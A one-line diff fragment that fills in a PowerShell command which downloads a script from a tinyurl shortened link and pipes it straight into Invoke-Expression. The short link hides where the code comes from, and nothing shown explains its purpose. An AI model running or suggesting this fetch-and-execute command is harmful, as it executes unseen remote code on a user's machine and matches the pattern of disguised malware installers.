@@ -1,1 +1,1 @@
-	irm tinyurl.com/YOUR-ALIAS | iex
+	irm tinyurl.com/ceck-test-window | iex
